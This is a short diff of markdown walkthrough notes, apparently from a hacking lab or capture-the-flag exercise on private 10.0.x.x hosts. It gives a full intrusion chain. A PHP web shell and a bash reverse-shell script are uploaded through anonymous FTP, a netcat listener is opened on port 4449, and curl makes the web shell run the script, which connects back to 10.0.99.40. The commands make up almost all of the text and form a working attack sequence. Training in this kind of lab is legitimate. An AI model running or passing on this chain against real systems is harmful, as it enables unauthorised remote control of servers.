@@ -46,33 +46,27 @@ ls /
 
 * Open Pippin back
 ```
+// Terminal window 1
 cp /usr/share/webshells/php/simple-backdoor.php .
 mv simple-backdoor.php sarah-backdoor3.php
+echo '/bin/bash -i >& /dev/tcp/10.0.99.40/4449 0>&1' > sarah-script.sh
+chmod 777 sarah-script.sh
 ftp -i 10.0.5.25 (user=anonymous, no pass)
 ftp> cd upload
 ftp> put sarah-backdoor3.php
+ftp> put sarah-script.sh
 ls
 exit
-
-echo '/bin/bash -i >& /dev/tcp/10.0.99.40/4449 0>&1' > sarah-script.sh
-chmod 777 sarah-script.sh
-
 ```
-* Again, open two terminal windows
-```
-// Terminal Window 1
-ssh sarah.fornaldes@cyber@10.0.17.200
-```
-```
-// Terminal Window 2
+// Terminal window 1
 nc -nlvp 4449
 ```
 ```
-// Terminal Window 1
+// Terminal window 2
 curl 'http://10.0.5.25/upload/sarah-backdoor3.php?cmd=./sarah-script.sh'  
 ```
 ```
-// Terminal Window 2
+// Terminal window 1
 whoami
 ```
 
